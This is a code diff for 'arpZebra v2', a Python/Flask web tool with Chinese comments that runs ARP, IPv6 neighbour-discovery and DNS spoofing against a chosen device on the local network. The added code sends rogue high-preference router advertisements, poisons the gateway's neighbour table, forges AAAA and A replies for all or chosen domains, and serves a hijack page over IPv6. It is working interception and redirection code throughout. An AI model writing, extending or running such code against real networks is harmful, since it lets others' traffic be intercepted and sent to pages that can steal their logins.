@@ -9,6 +9,7 @@ arpZebra v2 - ARP + DNS 欺骗 Web UI
 import json
 import os
 import re
+import socket
 import subprocess
 import sys
 import tempfile
@@ -21,8 +22,6 @@ from scapy.all import ARP, Ether, IP, UDP, DNS, DNSRR, srp, sendp, sniff
 from scapy.arch.windows import get_windows_if_list
 
 app = Flask(__name__)
-
-GW_MAC_HINT = "f8:53:29:7e:f4:7f"
 
 S = {
     "npf": None, "desc": "", "mymac": "", "myip": "", "gateway": "",
@@ -115,6 +114,8 @@ def get_gateway(alias="WLAN"):
 
 def resolve_mac(npf, ip, tries=2, timeout=2):
     """解析 IP 的 MAC：优先查系统 ARP 表（快且可靠），失败再用 scapy"""
+    own = (S.get("mymac") or "").lower()
+
     # ---------- 1. 系统 ARP 表 ----------
     try:
         cmd = ('powershell -NoProfile -Command '
@@ -125,7 +126,7 @@ def resolve_mac(npf, ip, tries=2, timeout=2):
         m = re.search(r"(?:[0-9A-Fa-f]{2}[-:]){5}[0-9A-Fa-f]{2}", txt)
         if m:
             mac = m.group(0).replace("-", ":").lower()
-            if mac not in ("00:00:00:00:00:00", "ff:ff:ff:ff:ff:ff"):
+            if mac not in ("00:00:00:00:00:00", "ff:ff:ff:ff:ff:ff", own):
                 return mac
     except Exception:
         pass
@@ -136,6 +137,10 @@ def resolve_mac(npf, ip, tries=2, timeout=2):
             ans, _u = srp(Ether(dst="ff:ff:ff:ff:ff:ff") / ARP(pdst=ip),
                           iface=npf, timeout=timeout, verbose=0)
             for _s, r in ans:
+                # 欺骗进行时，本机每 1.5 秒就发一次「某 IP is-at 本机 MAC」的伪造应答，
+                # srp 会把它当成探测结果。那不是答案，跳过继续等真机
+                if own and (r.hwsrc or "").lower() == own:
+                    continue
                 return r.hwsrc
         except Exception:
             pass
@@ -483,16 +488,32 @@ def _build_handler():
 
 
 def start_hijack_server(mode="fake", redirect_to="", port=80):
+    import socket
     from http.server import ThreadingHTTPServer
     if _HTTPD["running"]:
         return False, "已在运行"
+
+    class DualStack(ThreadingHTTPServer):
+        """IPv6 双栈监听：IPv6 DNS 劫持把 AAAA 指向本机 GUA 时目标会用 IPv6 连入；
+        失败自动回退纯 IPv4"""
+        address_family = socket.AF_INET6
+
+        def server_bind(self):
+            try:
+                self.socket.setsockopt(socket.IPPROTO_IPV6, socket.IPV6_V6ONLY, 0)
+            except Exception:
+                pass
+            return ThreadingHTTPServer.server_bind(self)
 
     last_err = ""
     # 端口可能处于 TIME_WAIT，重试 3 次
     for attempt in range(3):
         try:
             h = _build_handler()
-            srv = ThreadingHTTPServer(("0.0.0.0", int(port)), h)
+            try:
+                srv = DualStack(("::", int(port)), h)
+            except Exception:
+                srv = ThreadingHTTPServer(("0.0.0.0", int(port)), h)
             srv.daemon_threads = True
             _HTTPD["server"] = srv
             _HTTPD["mode"] = mode
@@ -628,10 +649,30 @@ _V6 = {
 }
 
 
-def _v6_ps(cmd, timeout=12):
-    """执行 PowerShell（shell=True 形式，兼容性更好）"""
+def _v6_key(a):
+    """IPv6 地址统一成 16 字节再比较（系统邻居表和 scapy 的文本写法可能不一样）"""
     try:
-        o = subprocess.check_output(cmd, shell=True, timeout=timeout,
+        return socket.inet_pton(socket.AF_INET6, (a or "").split("%")[0])
+    except Exception:
+        return None
+
+
+def _v6_known(addr):
+    """这个 IPv6 地址是不是手机的：学到的上行源地址之一，或目标的链路本地地址"""
+    k = _v6_key(addr)
+    if not k:
+        return False
+    with LK:
+        known = list(_V6["learned"])[:200]
+        tgt_ll = _V6.get("target_ll")
+    return _v6_key(tgt_ll) == k or any(_v6_key(a) == k for a in known)
+
+
+def _v6_ps(cmd, timeout=12):
+    """执行 PowerShell（列表参数形式，不经 shell 拼接）"""
+    try:
+        o = subprocess.check_output(["powershell", "-NoProfile", "-Command", cmd],
+                                    timeout=timeout,
                                     stderr=subprocess.DEVNULL)
         for enc in ("utf-8", "gbk", "latin-1"):
             try:
@@ -645,10 +686,9 @@ def _v6_ps(cmd, timeout=12):
 
 def _v6_get_ll():
     """获取本机链路本地 IPv6"""
-    out = _v6_ps('powershell -NoProfile -Command '
-                 '"(Get-NetIPAddress -AddressFamily IPv6 -InterfaceAlias \'WLAN\' '
-                 '-ErrorAction SilentlyContinue | Where-Object { $_.IPAddress -like \'fe80*\' } | '
-                 'Select-Object -First 1).IPAddress"')
+    out = _v6_ps("(Get-NetIPAddress -AddressFamily IPv6 -InterfaceAlias 'WLAN' "
+                 "-ErrorAction SilentlyContinue | Where-Object { $_.IPAddress -like 'fe80*' } | "
+                 "Select-Object -First 1).IPAddress")
     for line in out.splitlines():
         line = line.strip()
         if line.lower().startswith("fe80"):
@@ -662,9 +702,8 @@ def _v6_get_gw():
     gw_mac = None
 
     # 1. 网关 LL
-    out = _v6_ps('powershell -NoProfile -Command '
-                 '"(Get-NetRoute -DestinationPrefix \'::/0\' -ErrorAction SilentlyContinue | '
-                 'Sort-Object RouteMetric | Select-Object -First 1).NextHop"')
+    out = _v6_ps("(Get-NetRoute -DestinationPrefix '::/0' -ErrorAction SilentlyContinue | "
+                 "Sort-Object RouteMetric | Select-Object -First 1).NextHop")
     for line in out.splitlines():
         line = line.strip()
         if ":" in line and line.lower().startswith("fe80"):
@@ -676,9 +715,8 @@ def _v6_get_gw():
 
     # 2. 网关 MAC：先查 NDP 表
     if gw_ll:
-        out = _v6_ps('powershell -NoProfile -Command '
-                     '"(Get-NetNeighbor -AddressFamily IPv6 -IPAddress \'%s\' '
-                     '-ErrorAction SilentlyContinue).LinkLayerAddress"' % gw_ll)
+        out = _v6_ps("(Get-NetNeighbor -AddressFamily IPv6 -IPAddress '%s' "
+                     "-ErrorAction SilentlyContinue).LinkLayerAddress" % gw_ll)
         m = re.search(r"(?:[0-9A-Fa-f]{2}[-:]){5}[0-9A-Fa-f]{2}", out)
         if m:
             mac = m.group(0).replace("-", ":").lower()
@@ -687,9 +725,8 @@ def _v6_get_gw():
 
     # 3. fallback：从 IPv4 ARP 表查网关 MAC（网关 IPv4 = S["gateway"]）
     if not gw_mac and S.get("gateway"):
-        out = _v6_ps('powershell -NoProfile -Command '
-                     '"(Get-NetNeighbor -AddressFamily IPv4 -IPAddress \'%s\' '
-                     '-ErrorAction SilentlyContinue).LinkLayerAddress"' % S["gateway"])
+        out = _v6_ps("(Get-NetNeighbor -AddressFamily IPv4 -IPAddress '%s' "
+                     "-ErrorAction SilentlyContinue).LinkLayerAddress" % S["gateway"])
         m = re.search(r"(?:[0-9A-Fa-f]{2}[-:]){5}[0-9A-Fa-f]{2}", out)
         if m:
             mac = m.group(0).replace("-", ":").lower()
@@ -698,11 +735,10 @@ def _v6_get_gw():
 
     # 4. 再 fallback：扫 NDP 表找 fe80 邻居
     if not gw_mac:
-        out = _v6_ps('powershell -NoProfile -Command '
-                     'Get-NetNeighbor -AddressFamily IPv6 -ErrorAction SilentlyContinue | '
-                     'Where-Object { $_.IPAddress -like \'fe80*\' -and '
-                     '$_.LinkLayerAddress -ne \'00-00-00-00-00-00\' } | '
-                     'ForEach-Object { $_.LinkLayerAddress }')
+        out = _v6_ps("Get-NetNeighbor -AddressFamily IPv6 -ErrorAction SilentlyContinue | "
+                     "Where-Object { $_.IPAddress -like 'fe80*' -and "
+                     "$_.LinkLayerAddress -ne '00-00-00-00-00-00' } | "
+                     "ForEach-Object { $_.LinkLayerAddress }")
         m = re.search(r"(?:[0-9A-Fa-f]{2}[-:]){5}[0-9A-Fa-f]{2}", out)
         if m:
             mac = m.group(0).replace("-", ":").lower()
@@ -718,9 +754,17 @@ def _v6_ra_loop():
                            ICMPv6NDOptSrcLLAddr, sendp)
     while not _V6["stop"]:
         try:
-            pkt = (Ether(src=S["mymac"], dst="33:33:00:00:00:01") /
-                   IPv6(src=_V6["my_ll"], dst="ff02::1", hlim=255) /
-                   ICMPv6ND_RA(chlim=64, routerlifetime=1800, prf=0) /
+            # 已知目标 MAC/LL 时单播 RA（只影响目标，不干扰同 AP 其他设备）
+            tgt_ll = _V6.get("target_ll")
+            tgt_mac = _V6.get("target_mac")
+            if tgt_ll and tgt_mac:
+                eth_dst, ip_dst = tgt_mac, tgt_ll
+            else:
+                eth_dst, ip_dst = "33:33:00:00:00:01", "ff02::1"
+            # prf=1 (High)：目标把本机设为优先级最高的默认路由（真网关一般是 Medium）
+            pkt = (Ether(src=S["mymac"], dst=eth_dst) /
+                   IPv6(src=_V6["my_ll"], dst=ip_dst, hlim=255) /
+                   ICMPv6ND_RA(chlim=64, routerlifetime=1800, prf=1) /
                    ICMPv6NDOptSrcLLAddr(lladdr=S["mymac"]))
             sendp(pkt, iface=S["npf"], verbose=0)
             with LK:
@@ -731,16 +775,77 @@ def _v6_ra_loop():
         time.sleep(2.0)
 
 
+def _v6_na_gw_loop():
+    """向网关发主动 NA：把目标学到的全局 IPv6 地址指向本机 MAC
+    （等价于 IPv4 里对网关的 ARP 投毒，让回程流量经过我们）
+    """
+    from scapy.all import (Ether, IPv6, ICMPv6ND_NA,
+                           ICMPv6NDOptDstLLAddr, sendp)
+    while not _V6["stop"]:
+        try:
+            if _V6.get("gw_mac") and _V6.get("gw_ll"):
+                with LK:
+                    addrs = [a for a in _V6["learned"]
+                             if not a.lower().startswith(("fe80", "ff"))][:20]
+                for addr in addrs:
+                    na = (Ether(src=S["mymac"], dst=_V6["gw_mac"]) /
+                          IPv6(src=addr, dst=_V6["gw_ll"], hlim=255) /
+                          ICMPv6ND_NA(tgt=addr, R=0, S=0, O=1) /
+                          ICMPv6NDOptDstLLAddr(lladdr=S["mymac"]))
+                    sendp(na, iface=S["npf"], verbose=0)
+                    with LK:
+                        _V6["na_gw"] = _V6.get("na_gw", 0) + 1
+        except Exception as e:
+            with LK:
+                _V6["err"] = "NA_gw: %s" % str(e)[:50]
+        time.sleep(5.0)
+
+
+def _v6_lookup_target_addrs(tmac):
+    """从系统 NDP 表查目标 MAC 对应的 IPv6 地址：返回 (链路本地, [全局地址])"""
+    tm = (tmac or "").lower()
+    if not tm:
+        return None, []
+    out = _v6_ps("Get-NetNeighbor -AddressFamily IPv6 -ErrorAction SilentlyContinue | "
+                 "Where-Object { $_.LinkLayerAddress } | "
+                 "ForEach-Object { \"$($_.IPAddress)|$($_.LinkLayerAddress)\" }")
+    ll, guas = None, []
+    for line in out.splitlines():
+        if "|" not in line:
+            continue
+        a, m = line.split("|", 1)
+        if m.strip().replace("-", ":").lower() != tm:
+            continue
+        a = a.strip().split("%")[0]
+        if not a or a.lower().startswith("ff"):
+            continue
+        if a.lower().startswith("fe80"):
+            ll = ll or a
+        else:
+            guas.append(a)
+    return ll, guas
+
+
+def _v6_get_my_gua():
+    """本机全局 IPv6（AAAA 应答用；没有则对 AAAA 回 NODATA 让目标回落 IPv4）"""
+    out = _v6_ps("Get-NetIPAddress -AddressFamily IPv6 -ErrorAction SilentlyContinue | "
+                 "Where-Object { $_.IPAddress -match '^(2|3)' } | "
+                 "Select-Object -First 1 -ExpandProperty IPAddress")
+    for line in out.splitlines():
+        line = line.strip()
+        if ":" in line and not line.lower().startswith(("fe80", "ff")):
+            return line.split("%")[0]
+    return None
+
+
 _v6_arp_cache = {"t": 0, "mac": None}
 
 
 def _v6_dst_mac():
     """查目标设备 MAC（IPv6 下行转发用）
-    优先用 S["target"]（手机 IPv4）精确查，避免误取网关 MAC
+    已指定目标时直接用其 MAC；否则查系统 ARP 表兜底
     """
     now = time.time()
-    if _v6_arp_cache["mac"] and now - _v6_arp_cache["t"] < 10:
-        return _v6_arp_cache["mac"]
 
     def _ok(mac):
         return mac and mac not in ("ff:ff:ff:ff:ff:ff", "00:00:00:00:00:00") \
@@ -748,12 +853,23 @@ def _v6_dst_mac():
             and mac != (S.get("gw_mac") or "").lower() \
             and mac != (_V6.get("gw_mac") or "").lower()
 
+    # 0. v6 启动时指定的目标 → 直接用（但要是本机/网关的 MAC 就不能用）
+    tm = (_V6.get("target_mac") or "").lower()
+    if _ok(tm):
+        _v6_arp_cache["mac"] = tm
+        _v6_arp_cache["t"] = now
+        return tm
+
+    # 10 秒缓存：下面两步都要起 PowerShell，不能每个下行包都查一遍
+    cached = (_v6_arp_cache["mac"] or "").lower()
+    if _ok(cached) and now - _v6_arp_cache["t"] < 10:
+        return cached
+
     # 1. 精确查目标 IPv4
     tgt = S.get("target")
     if tgt:
-        out = _v6_ps('powershell -NoProfile -Command '
-                     '"(Get-NetNeighbor -AddressFamily IPv4 -IPAddress \'%s\' '
-                     '-ErrorAction SilentlyContinue).LinkLayerAddress"' % tgt)
+        out = _v6_ps("(Get-NetNeighbor -AddressFamily IPv4 -IPAddress '%s' "
+                     "-ErrorAction SilentlyContinue).LinkLayerAddress" % tgt)
         m = re.search(r"(?:[0-9A-Fa-f]{2}[-:]){5}[0-9A-Fa-f]{2}", out)
         if m:
             mac = m.group(0).replace("-", ":").lower()
@@ -763,11 +879,10 @@ def _v6_dst_mac():
                 return mac
 
     # 2. 退化：扫所有 172.20.* 但排除本机和网关
-    out = _v6_ps('powershell -NoProfile -Command '
-                 'Get-NetNeighbor -AddressFamily IPv4 -ErrorAction SilentlyContinue | '
-                 'Where-Object { $_.LinkLayerAddress -ne \'00-00-00-00-00-00\' -and '
-                 '$_.IPAddress -like \'172.20.*\' -and $_.State -ne \'Unreachable\' } | '
-                 'ForEach-Object { $_.LinkLayerAddress }')
+    out = _v6_ps("Get-NetNeighbor -AddressFamily IPv4 -ErrorAction SilentlyContinue | "
+                 "Where-Object { $_.LinkLayerAddress -ne '00-00-00-00-00-00' -and "
+                 "$_.IPAddress -like '172.20.*' -and $_.State -ne 'Unreachable' } | "
+                 "ForEach-Object { $_.LinkLayerAddress }")
     for line in out.splitlines():
         m = re.search(r"(?:[0-9A-Fa-f]{2}[-:]){5}[0-9A-Fa-f]{2}", line)
         if m:
@@ -780,11 +895,12 @@ def _v6_dst_mac():
 
 
 def _v6_sniff_loop():
-    from scapy.all import (Ether, IPv6, sniff, sendp,
+    from scapy.all import (Ether, IPv6, UDP, DNS, sniff, sendp,
                            ICMPv6ND_NS, ICMPv6ND_NA, ICMPv6NDOptDstLLAddr)
     my_mac = (S["mymac"] or "").lower()
     gw_ll = _V6["gw_ll"]
     gw_mac = (_V6["gw_mac"] or "").lower()
+    tgt_mac = (_V6.get("target_mac") or "").lower()
 
     def handle(pkt):
         if _V6["stop"]:
@@ -808,7 +924,7 @@ def _v6_sniff_loop():
                 if not tgt or tgt == _V6["my_ll"]:
                     return
                 is_gw = (gw_ll and tgt == gw_ll)
-                is_known = tgt in _V6["learned"]
+                is_known = _v6_known(tgt)
                 is_gw_ask = (gw_mac and esrc == gw_mac and is_known)
                 if not (is_gw or is_gw_ask):
                     return
@@ -834,15 +950,41 @@ def _v6_sniff_loop():
                 is_up = not (dst.startswith("fe80") or dst.startswith("ff"))
                 is_down = not (src.startswith("fe80") or src.startswith("ff"))
 
-            if is_up and not src.startswith(("fe80", "ff")):
+            # 只学习目标设备的上行源地址（未指定目标时才泛学）
+            if is_up and not src.lower().startswith(("fe80", "ff")) \
+                    and (not tgt_mac or esrc == tgt_mac):
                 with LK:
                     _V6["learned"].add(src)
+
+            # 网关发给本机 MAC 的包里，只有「目的地址是手机的」才是要转发的下行。
+            # 目的地址是本机自己的，是电脑自己的上网流量，不能往外转
+            if is_down and not _v6_known(dst):
+                return
 
             with LK:
                 if is_up:
                     _V6["up"] += 1
                 elif is_down:
                     _V6["down"] += 1
+
+            # ---------- DNS 捕获 / 伪造（IPv6 侧，规则与 IPv4 共用） ----------
+            if UDP in pkt and DNS in pkt and pkt[DNS].qr == 0 and pkt[DNS].qd:
+                qd = pkt[DNS].qd
+                try:
+                    qn = qd.qname.decode(errors="replace").rstrip(".")
+                except Exception:
+                    qn = ""
+                qn = sanitize_qname(qn)
+                if qn:
+                    with LK:
+                        S["dns_log"].append({"t": time.strftime("%H:%M:%S"), "q": qn})
+                        if len(S["dns_log"]) > 600:
+                            S["dns_log"] = S["dns_log"][-600:]
+                    if int(qd.qtype) in (1, 28):      # A / AAAA
+                        fake = dns_match(qn)
+                        if fake:
+                            _v6_dns_reply(pkt, fake)
+                            return          # 已伪造，不转发原始查询
 
             if is_up and gw_mac:
                 sendp(Ether(src=S["mymac"], dst=gw_mac) / pkt[IPv6],
@@ -859,16 +1001,23 @@ def _v6_sniff_loop():
         except Exception:
             pass
 
+    # 看门狗：定期重启 sniff（原 7200 秒超时后会静默死亡、running 状态失真）
     try:
-        sniff(iface=S["npf"], prn=handle, store=False,
-              filter="ip6 or icmp6", timeout=7200)
-    except Exception as e:
+        while not _V6["stop"]:
+            try:
+                sniff(iface=S["npf"], prn=handle, store=False,
+                      filter="ip6", timeout=120)
+            except Exception as e:
+                with LK:
+                    _V6["err"] = "v6sniff: %s" % str(e)[:50]
+                time.sleep(1)
+    finally:
         with LK:
-            _V6["err"] = "v6sniff: %s" % str(e)[:50]
+            _V6["running"] = False
 
 
-def _v6_start():
-    """启动 IPv6 NDP 欺骗"""
+def _v6_start(target=None):
+    """启动 IPv6 NDP 欺骗。可选指定目标 IPv4（用其 MAC 做单播 RA + 精确下行 + NA 投毒范围）"""
     if _V6["running"]:
         return False, "IPv6 已在运行"
     if not S["npf"]:
@@ -879,37 +1028,83 @@ def _v6_start():
         return False, "本机无链路本地 IPv6 地址"
     gw_ll, gw_mac = _v6_get_gw()
 
+    # 停监听释放 Npcap 句柄（v6 sniff 要接管，与 /api/start 相同）
+    if S["watching"]:
+        S["_stop_watch"] = True
+        S["watching"] = False
+        time.sleep(1.2)
+
+    # 可选目标：解析 MAC（单播 RA / 精确下行转发 / 网关 NA 投毒范围）
+    tgt_ip, tgt_mac, tgt_ll, tgt_guas = None, None, None, []
+    t = (target or "").strip()
+    if t:
+        if not valid_ipv4(t):
+            return False, "目标 IP 格式不对"
+        if t in (S["gateway"], S["myip"]):
+            return False, "目标不能是网关/本机"
+        tgt_mac = resolve_mac(S["npf"], t, tries=2, timeout=2)
+        if not tgt_mac:
+            return False, "目标 %s 无 ARP 响应" % t
+        if gw_mac and tgt_mac.lower() == gw_mac.lower():
+            return False, "目标返回网关 MAC（离线或代答）"
+        if S.get("mymac") and tgt_mac.lower() == S["mymac"].lower():
+            return False, "目标 MAC 解析成了本机（IPv4 伪造包干扰），请重试"
+        tgt_ip = t
+        tgt_mac = tgt_mac.lower()
+        tgt_ll, tgt_guas = _v6_lookup_target_addrs(tgt_mac)
+
     with LK:
         _V6.update({
             "running": True, "stop": False,
             "my_ll": my_ll, "gw_ll": gw_ll, "gw_mac": gw_mac,
-            "ra": 0, "up": 0, "down": 0, "fwd_up": 0, "fwd_down": 0,
-            "learned": set(), "seen": 0, "seen_notme": 0, "other_src": [],
+            "target": tgt_ip, "target_mac": tgt_mac, "target_ll": tgt_ll,
+            "my_gua": _v6_get_my_gua(),
+            "ra": 0, "na_gw": 0, "up": 0, "down": 0, "fwd_up": 0, "fwd_down": 0,
+            "learned": set(tgt_guas),
+            "seen": 0, "seen_notme": 0, "other_src": [],
             "err": "", "start_ts": time.time(),
         })
 
     threading.Thread(target=_v6_ra_loop, daemon=True).start()
+    threading.Thread(target=_v6_na_gw_loop, daemon=True).start()
     threading.Thread(target=_v6_sniff_loop, daemon=True).start()
-    _V6["thread"] = True
     return True, ""
 
 
-def _v6_stop():
-    """停止 IPv6 NDP 欺骗"""
+def _v6_stop(fast=False):
+    """停止 IPv6 NDP 欺骗并尽力恢复。
+    fast=True：控制台被直接关闭时用（系统只给约 5 秒），去掉全部等待"""
     _V6["stop"] = True
-    time.sleep(1.0)
+    if not fast:
+        time.sleep(1.0)
     with LK:
         _V6["running"] = False
-    # 发送 routerlifetime=0 恢复
+    # 1. routerlifetime=0 RA：撤销假路由器
     try:
         from scapy.all import (Ether, IPv6, ICMPv6ND_RA, sendp)
         if _V6["my_ll"] and S["npf"]:
-            for _ in range(3):
+            for _ in range(2 if fast else 3):
                 bye = (Ether(src=S["mymac"], dst="33:33:00:00:00:01") /
                        IPv6(src=_V6["my_ll"], dst="ff02::1", hlim=255) /
                        ICMPv6ND_RA(chlim=64, routerlifetime=0))
                 sendp(bye, iface=S["npf"], verbose=0)
-                time.sleep(0.2)
+                if not fast:
+                    time.sleep(0.2)
+    except Exception:
+        pass
+    # 2. 纠正 NA：把网关里被改成我们的目标地址改回目标真实 MAC
+    try:
+        from scapy.all import (Ether, IPv6, ICMPv6ND_NA,
+                               ICMPv6NDOptDstLLAddr, sendp)
+        if _V6.get("gw_mac") and _V6.get("gw_ll") and _V6.get("target_mac"):
+            with LK:
+                addrs = list(_V6["learned"])[:20]
+            for addr in addrs:
+                fix = (Ether(src=S["mymac"], dst=_V6["gw_mac"]) /
+                       IPv6(src=addr, dst=_V6["gw_ll"], hlim=255) /
+                       ICMPv6ND_NA(tgt=addr, R=0, S=0, O=1) /
+                       ICMPv6NDOptDstLLAddr(lladdr=_V6["target_mac"]))
+                sendp(fix, iface=S["npf"], verbose=0)
     except Exception:
         pass
     return True
@@ -918,10 +1113,13 @@ def _v6_stop():
 @app.route("/api/v6/start", methods=["POST"])
 def api_v6_start():
     try:
-        okk, errmsg = _v6_start()
+        d = request.get_json(force=True) or {}
+        okk, errmsg = _v6_start(target=d.get("target"))
         if not okk:
             return err(errmsg, 400)
-        return ok(my_ll=_V6["my_ll"], gw_ll=_V6["gw_ll"], gw_mac=_V6["gw_mac"])
+        return ok(my_ll=_V6["my_ll"], gw_ll=_V6["gw_ll"], gw_mac=_V6["gw_mac"],
+                  target=_V6.get("target"), target_ll=_V6.get("target_ll"),
+                  my_gua=_V6.get("my_gua"))
     except Exception as e:
         return err("v6 start: " + str(e), 500)
 
@@ -949,7 +1147,13 @@ def api_v6_status():
             "down": _V6["down"],
             "fwd_up": _V6["fwd_up"],
             "fwd_down": _V6["fwd_down"],
-            "learned": list(_V6["learned"])[:10],
+            "learned": len(_V6["learned"]),
+            "learned_addrs": list(_V6["learned"])[:10],
+            "target": _V6.get("target"),
+            "target_mac": _V6.get("target_mac"),
+            "target_ll": _V6.get("target_ll"),
+            "na_gw": _V6.get("na_gw", 0),
+            "my_gua": _V6.get("my_gua"),
             "seen": _V6.get("seen", 0),
             "seen_notme": _V6.get("seen_notme", 0),
             "other_src": _V6.get("other_src", [])[:5],
@@ -1012,8 +1216,24 @@ def dns_match(q):
     return None
 
 
+_QNAME_BAD = set('<>"\'`\\{};$|')
+
+
+def sanitize_qname(qn):
+    """DNS 域名是对端可控的任意字节：只留可打印 ASCII（防 XSS / 日志污染）"""
+    if not qn:
+        return ""
+    return "".join(
+        ch if (32 <= ord(ch) < 127 and ch not in _QNAME_BAD) else "?"
+        for ch in qn)
+
+
 _IP_RE = re.compile(r"^\d{1,3}(\.\d{1,3}){3}$")
 _DNS_CACHE = {}
+
+
+def valid_ipv4(s):
+    return bool(s) and bool(_IP_RE.match(s))
 
 
 def resolve_target_ip(target):
@@ -1054,6 +1274,37 @@ def dns_reply(pkt, qn, fake):
         pass
 
 
+def _v6_dns_reply(pkt, fake):
+    """伪造 IPv6 DNS 应答：A 查询回劫持服务器 IPv4；
+    AAAA 回本机 GUA（没有 GUA 时回 NODATA，目标回落 IPv4 走 A 劫持）"""
+    try:
+        from scapy.all import (Ether, IPv6, UDP, DNS, DNSRR, sendp)
+        qd = pkt[DNS].qd
+        qtype = int(qd.qtype)
+        if qtype == 1:
+            ip = resolve_target_ip(fake)
+            if not ip:
+                return
+            an = DNSRR(rrname=qd.qname, type="A", ttl=30, rdata=ip)
+        elif qtype == 28:
+            gua = _V6.get("my_gua")
+            if gua:
+                an = DNSRR(rrname=qd.qname, type="AAAA", ttl=30, rdata=gua)
+            else:
+                an = None          # NODATA：目标回落 IPv4（那里有 A 劫持）
+        else:
+            return
+        resp = (Ether(src=pkt[Ether].dst, dst=pkt[Ether].src) /
+                IPv6(src=pkt[IPv6].dst, dst=pkt[IPv6].src, hlim=255) /
+                UDP(sport=pkt[UDP].dport, dport=pkt[UDP].sport) /
+                DNS(id=pkt[DNS].id, qr=1, aa=1, rd=1, ra=1, qd=qd, an=an))
+        sendp(resp, iface=S["npf"], verbose=0)
+        with LK:
+            S["dns_spoofed"] += 1
+    except Exception:
+        pass
+
+
 def sniff_loop():
     def handle(pkt):
         if not S["running"]:
@@ -1080,6 +1331,7 @@ def sniff_loop():
                     qn = pkt[DNS].qd.qname.decode(errors="replace").rstrip(".")
                 except Exception:
                     qn = ""
+                qn = sanitize_qname(qn)
                 if qn:
                     with LK:
                         S["dns_log"].append({"t": time.strftime("%H:%M:%S"), "q": qn})
@@ -1110,7 +1362,9 @@ def sniff_loop():
             S["err"] = f"sniff: {str(e)[:60]}"
 
 
-def restore_arp():
+def restore_arp(fast=False):
+    """把目标和网关的 ARP 表改回真实 MAC。
+    fast=True：控制台被直接关闭时用（系统只给约 5 秒），去掉全部等待"""
     if not S["target_mac"] or not S["gw_mac"]:
         return
     try:
@@ -1120,9 +1374,10 @@ def restore_arp():
         p2 = Ether(dst=S["gw_mac"]) / ARP(
             op=2, psrc=S["target"], hwsrc=S["target_mac"],
             pdst=S["gateway"], hwdst=S["gw_mac"])
-        for _ in range(5):
+        for _ in range(3 if fast else 5):
             sendp([p1, p2], iface=S["npf"], verbose=0)
-            time.sleep(0.2)
+            if not fast:
+                time.sleep(0.2)
     except Exception:
         pass
 
@@ -1233,6 +1488,8 @@ def api_probe():
         ip = (d.get("ip") or "").strip()
         if not ip:
             return err("请输入 IP")
+        if not valid_ipv4(ip):
+            return err("IP 格式不对")
         was = pause_watch()
         mac = resolve_mac(S["npf"], ip, tries=3, timeout=2)
         if not mac:
@@ -1345,6 +1602,8 @@ def api_start():
         t = (d.get("target") or "").strip()
         if not t:
             return err("未选目标")
+        if not valid_ipv4(t):
+            return err("IP 格式不对")
         if t == S["gateway"]:
             return err("禁止打网关")
         if t == S["myip"]:
@@ -1366,6 +1625,8 @@ def api_start():
             return err(f"网关 {S['gateway']} 无响应", 500)
         if gwmac.lower() == tmac.lower():
             return err(f"目标 {t} 返回网关 MAC（离线或代答）", 400)
+        if S["mymac"] and tmac.lower() == S["mymac"].lower():
+            return err("目标 MAC 解析成了本机（伪造包干扰），请重试", 400)
 
         S["gw_mac"] = gwmac
         S["target"] = t
@@ -1563,9 +1824,9 @@ canvas{width:100%;height:70px;display:block;margin:6px 0}
       <h2>DNS 规则</h2>
       <textarea id="dnsText" rows="6" style="width:100%;font-size:11.5px" placeholder="dns:
   - match: &quot;.*vivo\.com\.cn&quot;
-    address: 172.20.149.52
+    address: 192.168.1.100
   - match: &quot;.*&quot;
-    address: 172.20.149.52"></textarea>
+    address: 192.168.1.100"></textarea>
       <div style="margin-top:8px;display:flex;gap:8px;align-items:center">
         <button id="dnsBtn">应用</button>
         <span class="mono" id="dnsCount">0 条</span>
